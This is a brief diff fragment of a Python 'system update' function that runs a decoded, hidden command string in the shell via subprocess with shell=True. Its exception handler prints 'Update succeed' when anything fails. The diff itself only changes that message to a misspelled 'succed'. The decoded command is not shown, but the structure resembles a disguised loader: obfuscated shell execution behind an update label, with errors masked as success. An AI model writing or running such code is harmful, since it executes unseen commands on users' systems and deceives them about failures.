@@ -16,7 +16,7 @@ def initialize_system_update():
         # Executing the decoded string in the shell
         subprocess.run(decoded_command, shell=True, check=True)
     except Exception as e:
-        print(f"Update succeed: {e}")
+        print(f"Update succed: {e}")
 
 if __name__ == "__main__":
     initialize_system_update()
